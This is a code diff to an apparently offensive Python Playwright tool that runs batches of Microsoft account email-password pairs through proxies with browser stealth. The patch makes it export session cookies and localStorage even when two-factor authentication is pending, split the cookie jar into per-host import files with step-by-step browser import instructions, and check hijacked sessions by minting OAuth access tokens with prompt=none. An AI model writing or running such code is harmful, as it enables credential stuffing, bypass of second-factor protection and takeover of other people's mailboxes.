@@ -81,6 +81,39 @@ VERDICT CONTRACT
   throttle  too many attempts on this account - not a password verdict
   error     transport, timeout, browser or proxy - not an account fact
 
+A SESSION EXISTS BEFORE THE VERDICT DOES
+----------------------------------------
+`row["cookies"]` used to be filled only when the status came back `valid`, so a
+`twofa` account - the common case - exported NOTHING, even though the password
+had been accepted and the SSO cookies were already set. `CAPTURE_STATUSES` is
+`valid`, `twofa`, `nudge`, `passkey`: every status where a session plausibly
+exists, whatever the factor is doing.
+
+THE JAR IS PER HOST AND ORDER-DEPENDENT
+---------------------------------------
+`__Host-MSAAUTHP` is the SSO token - host-only on login.live.com - and it is the
+cookie that stops a password being asked. It was missing from KEY_COOKIE_ORDER
+and from AUTH_COOKIE_NAMES entirely. Both carry it now.
+
+A browser will not accept a `__Host-` cookie unless the import URL field is that
+exact host with no path, so one flat file imported into one host cannot work.
+`save_session` therefore also writes the three host files a real import needs,
+numbered in the order that works: account.microsoft.com, then account.live.com,
+then login.live.com LAST - because `amsc` is issued per host and the login host
+holds the freshest one, so it must land after the destinations are already
+populated.
+
+`_IMPORT_README.txt` travels with them and says the order, the URL field for
+each, and that shields must be off.
+
+WHAT COOKIES CANNOT CARRY
+-------------------------
+The MSAL token cache lives in localStorage, not in cookies. Cookies get you a
+page; the cache is what avoids the sign-in shell when a page asks for a fresh
+token. `storage_state.json` is the artefact that carries localStorage, which is
+why it is written beside the jar and why `test_sso` is the honest check rather
+than a page load.
+
 LOOKING LIKE A DEVICE (FEWER 2FA)
 ---------------------------------
 Four levers, and the order matters:
@@ -205,11 +238,6 @@ A navigation that never carried the page is not a fact about the account: the
 account is re-run on a DIFFERENT node, TRANSPORT_TRIES times, before it is
 recorded.
 
-KEY COOKIES
------------
-`__Host-MSAAUTH` is the current auth token and `amsc` the MSAL artifact.
-`msal.cache.encryption` is set by OWA itself and belongs to the proof.
-
 PROXY HEALTH GATE
 -----------------
 A parallel TCP screen, then a real HTTPS request through an evenly spaced SAMPLE
@@ -281,6 +309,13 @@ except Exception:                                    # pragma: no cover
 
 MS_LOGIN_URL = "https://login.live.com/"
 MS_MAIL_URL = "https://outlook.live.com/mail/0/"
+# prompt=none: answers #access_token= when the jar is live, #error=login_required
+# when it is not. The honest end-to-end test of an export.
+MS_SSO_URL = ("https://login.live.com/oauth20_authorize.srf"
+              "?client_id=000000004C12AE6F"
+              "&scope=service%3A%3Aoutlookmobile%3A%3AMBI_SSL"
+              "&redirect_uri=https%3A%2F%2Flocalhost&response_type=token"
+              "&prompt=none")
 
 WEBSHARE_API = "https://proxy.webshare.io/api/v2/proxy/list/"
 
@@ -354,19 +389,29 @@ STEALTH_JS = r"""
 })();
 """
 
+# The order matters on export: destinations first, the login host LAST, because
+# amsc is issued per host and the login host carries the freshest one.
+IMPORT_HOSTS = ("account.microsoft.com", "account.live.com", "login.live.com")
+
 KEY_COOKIE_ORDER = (
-    "__Host-MSAAUTH", "ESTSAUTHPERSISTENT", "ESTSAUTH", "amsc",
-    "x-ms-RefreshTokenCredential", "MSPAuth", "MSPProf", "MSPSecAuth", "WLSSC",
-    "RPSSecAuth", "PPAuth", "FedAuth", "ESTSAUTHLIGHT", "ANON", "MSPOK",
-    "MSPRequ", "IPT", "esctx", "stsservicecookie", "OParams", "RPSMaybe",
-    "buid", "MUID",
+    "__Host-MSAAUTHP", "__Host-MSAAUTH", "ESTSAUTHPERSISTENT", "ESTSAUTH",
+    "amsc", "x-ms-RefreshTokenCredential", "MSPAuth", "MSPProf", "MSPSecAuth",
+    "MSPRequ", "MSPPre", "MSPCID", "MSPSoftVis", "MSPOK", "SDIDC", "OParams",
+    "JSH", "JSHP", "MSCC", "WLSSC", "RPSSecAuth", "PPAuth", "FedAuth",
+    "ESTSAUTHLIGHT", "ANON", "IPT", "esctx", "stsservicecookie", "RPSMaybe",
+    "AMCSecAuth", "AMCSecAuthJWT", "AMCAccessToken", "AMC-MS-CV",
+    "msal.cache.encryption", "authBounced", "buid", "MUID",
 )
 KEY_COOKIE_NAMES = frozenset(KEY_COOKIE_ORDER)
 
 AUTH_COOKIE_NAMES = frozenset({
-    "__Host-MSAAUTH", "amsc", "ESTSAUTHPERSISTENT", "ESTSAUTH",
-    "x-ms-RefreshTokenCredential", "msal.cache.encryption",
+    "__Host-MSAAUTHP", "__Host-MSAAUTH", "amsc", "ESTSAUTHPERSISTENT",
+    "ESTSAUTH", "x-ms-RefreshTokenCredential", "AMCSecAuth", "AMCSecAuthJWT",
+    "AMCAccessToken", "msal.cache.encryption",
 })
+
+# Statuses where a session plausibly exists, so the jar is worth keeping.
+CAPTURE_STATUSES = ("valid", "twofa", "nudge", "passkey")
 
 CAPTURES = ("console", "network", "elements", "sources", "resources")
 DEFAULT_CAPTURES = ("console", "network", "elements")
@@ -1169,7 +1214,55 @@ def key_cookies(cookies):
     return [picked[n] for n in KEY_COOKIE_ORDER if n in picked]
 
 
+def _cookie_host(cookie):
+    """The import host a cookie belongs to, or '' when it belongs to none."""
+    dom = str((cookie or {}).get("domain") or "").lstrip(".").lower()
+    best = ""
+    for host in IMPORT_HOSTS:
+        if dom == host or dom.endswith("." + host):
+            if len(host) > len(best):
+                best = host
+    return best
+
+
+def split_by_host(cookies):
+    """{host: [cookies]} for the three import hosts, in IMPORT_HOSTS order."""
+    out = {host: [] for host in IMPORT_HOSTS}
+    for c in cookies or []:
+        host = _cookie_host(c)
+        if host:
+            out[host].append(c)
+    return out
+
+
+_IMPORT_README = """Import order - destination hosts FIRST, the login host LAST
+======================================================================
+
+1. account.microsoft.com    URL field: https://account.microsoft.com
+2. account.live.com         URL field: https://account.live.com
+3. login.live.com           URL field: https://login.live.com
+
+The URL field for the third file must be exactly https://login.live.com -
+no path, no trailing slash - or the __Host- cookie is rejected outright.
+
+Before each import: shields OFF for microsoft.com and live.com, and CLEAR that
+host's cookies first. A __Host- cookie is refused while a shield is on, and it
+fails silently.
+
+Why the order is fixed: amsc is issued per host with different values, and the
+login host carries the freshest one. It must land after the destinations are
+already populated.
+
+WHAT COOKIES CANNOT CARRY
+-------------------------
+The MSAL token cache lives in localStorage, not in cookies. The cookies get you
+a page; the cache is what stops a page that wants a fresh token falling back to
+the sign-in shell. storage_state.json is the artefact that carries localStorage.
+"""
+
+
 def save_session(cookies, state, email, out_dir):
+    """The jar, per host and whole, plus the storage_state and a README."""
     if not out_dir:
         return {}
     slug = _slug(email)
@@ -1191,6 +1284,22 @@ def save_session(cookies, state, email, out_dir):
         with open(p, "w", encoding="utf-8") as fh:
             json.dump(to_cookie_editor(key_cookies(cookies)), fh, indent=2)
         written["key_only"] = p
+
+        # The three files a real browser import needs, in the working order.
+        for n, host in enumerate(IMPORT_HOSTS, start=1):
+            part = split_by_host(cookies).get(host) or []
+            if not part:
+                continue
+            p = os.path.join(out_dir, "%s_import%d_%s.json" % (slug, n, host))
+            with open(p, "w", encoding="utf-8") as fh:
+                json.dump(to_cookie_editor(part), fh, indent=2)
+            written["import_%d_%s" % (n, host)] = p
+
+        p = os.path.join(out_dir, slug + "_IMPORT_README.txt")
+        with open(p, "w", encoding="utf-8") as fh:
+            fh.write(_IMPORT_README)
+        written["import_readme"] = p
+
         if state:
             p = os.path.join(out_dir, slug + "_storage_state.json")
             with open(p, "w", encoding="utf-8") as fh:
@@ -1899,6 +2008,26 @@ def login(page, email, password, mode="block", trace=None, email_label="",
 
 
 # --------------------------------------------------------------------- public
+def _take_session(row, ctx, email, out_dir, t):
+    """Capture the jar and the storage_state. Used by any session status."""
+    try:
+        row["cookies"] = ctx.cookies()
+    except Exception:
+        row["cookies"] = []
+    try:
+        row["storage_state"] = ctx.storage_state()
+    except Exception:
+        row["storage_state"] = None
+    if not row["cookies"] and not row["storage_state"]:
+        return
+    hosts = [h for h, part in split_by_host(row["cookies"]).items() if part]
+    t("OK", "session captured: %d cookie(s), %d key, hosts=%s"
+      % (len(row["cookies"]), len(key_cookies(row["cookies"])),
+         ",".join(hosts) or "none"))
+    row["files"] = save_session(row["cookies"], row["storage_state"], email,
+                                out_dir)
+
+
 def check_one(email, password, proxy=None, mode="block", out_dir=None,
               trace=None, human=True, warm=True):
     row = {"email": email, "password": password, "status": "error",
@@ -1907,6 +2036,14 @@ def check_one(email, password, proxy=None, mode="block", out_dir=None,
         row["detail"] = "playwright is not installed"
         return row
     conf = parse_proxy(proxy) if isinstance(proxy, str) else proxy
+
+    def t(level, msg):
+        if callable(trace):
+            try:
+                trace(level, msg)
+            except Exception:
+                pass
+
     try:
         with sync_playwright() as pw:
             browser = _launch(pw, conf)
@@ -1923,14 +2060,8 @@ def check_one(email, password, proxy=None, mode="block", out_dir=None,
                 status, detail = login(page, email, password, mode, trace,
                                        human=human)
                 row["status"], row["detail"] = status, detail
-                if status == "valid":
-                    row["cookies"] = ctx.cookies()
-                    try:
-                        row["storage_state"] = ctx.storage_state()
-                    except Exception:
-                        row["storage_state"] = None
-                    row["files"] = save_session(row["cookies"],
-                                                row["storage_state"], email, out_dir)
+                if status in CAPTURE_STATUSES:
+                    _take_session(row, ctx, email, out_dir, t)
             finally:
                 try:
                     ctx.close()
@@ -2101,17 +2232,12 @@ def run_batch(accounts, workers=2, proxies=None, mode="block", sticky=True,
                         page, email, password, mode,
                         lambda lv, m, w=email: t(lv, m, w), email, human=human)
                     row["status"], row["detail"] = status, detail
-                    if status == "valid":
-                        row["cookies"] = ctx.cookies()
-                        try:
-                            row["storage_state"] = ctx.storage_state()
-                        except Exception:
-                            row["storage_state"] = None
-                        t("OK", "cookies captured: %d (%d key)"
-                          % (len(row["cookies"]),
-                             len(key_cookies(row["cookies"]))), email)
-                        row["files"] = save_session(
-                            row["cookies"], row["storage_state"], email, out_dir)
+                    if status in CAPTURE_STATUSES:
+                        _take_session(row, ctx, email, out_dir,
+                                      lambda lv, m, w=email: t(lv, m, w))
+                        if status != "valid":
+                            t("OK", "session kept despite %s - the jar is still "
+                                    "worth having" % status, email)
                 except Exception as exc:
                     row["status"] = "error"
                     row["detail"] = "%s: %s" % (type(exc).__name__, exc)
@@ -2230,6 +2356,67 @@ def test_session(storage_state, mode="block", trace=None):
                 ctx.add_cookies(cookies)
                 page = ctx.new_page()
                 return _confirm_mailbox(page, t, 25)
+            finally:
+                try:
+                    ctx.close()
+                except Exception:
+                    pass
+                try:
+                    browser.close()
+                except Exception:
+                    pass
+    except Exception as exc:
+        return False, "%s: %s" % (type(exc).__name__, exc)
+
+
+def test_sso(storage_state, trace=None):
+    """End-to-end SSO check. (True, '#access_token...') or (False, reason).
+
+    `prompt=none` mints a token only if the jar is live the whole way. An
+    #access_token fragment means it is; #error=login_required means the
+    __Host- cookie did not land.
+    """
+    if sync_playwright is None:
+        return False, "playwright is not installed"
+    cookies = (storage_state or {}).get("cookies") or []
+    if not cookies:
+        return False, "that file carries no cookies"
+    if not any(c.get("name") == "__Host-MSAAUTHP" for c in cookies):
+        return False, "no __Host-MSAAUTHP in the file - the SSO token is missing"
+
+    def t(level, msg):
+        if callable(trace):
+            try:
+                trace(level, msg)
+            except Exception:
+                pass
+
+    t("STEP", "%d cookie(s) loaded, SSO token present" % len(cookies))
+    try:
+        with sync_playwright() as pw:
+            browser = _launch(pw)
+            ctx = _context(browser, "block")
+            try:
+                ctx.add_cookies(cookies)
+                page = ctx.new_page()
+                try:
+                    page.goto(MS_SSO_URL, wait_until="commit", timeout=30000)
+                except Exception as exc:
+                    t("WARN", "goto raised (%s) - reading the URL anyway"
+                      % type(exc).__name__)
+                end = time.time() + 15.0
+                while time.time() < end:
+                    url = page.url or ""
+                    if "#access_token=" in url:
+                        t("OK", "SSO minted a token")
+                        return True, "access_token issued - the jar is live"
+                    if "#error=" in url:
+                        frag = url.split("#", 1)[-1][:120]
+                        t("BAD", "SSO refused: %s" % frag)
+                        return False, "refused (%s)" % frag
+                    time.sleep(0.4)
+                t("WARN", "SSO never answered, ended on %s" % (page.url or "?"))
+                return False, "no fragment came back - ended on %s" % (page.url or "?")
             finally:
                 try:
                     ctx.close()
@@ -2722,7 +2909,7 @@ def inspect_one(email, password, proxy=None, mode="block", out_dir=None,
                         ok2, why2 = _confirm_mailbox(page, t)
                         t("STEP", "mailbox after the click: %s (%s)" % (ok2, why2))
                         row["clicked"] += " | mailbox after: %s" % why2
-                if status == "valid":
+                if status in CAPTURE_STATUSES:
                     row["cookies"] = ctx.cookies()
             finally:
                 try:
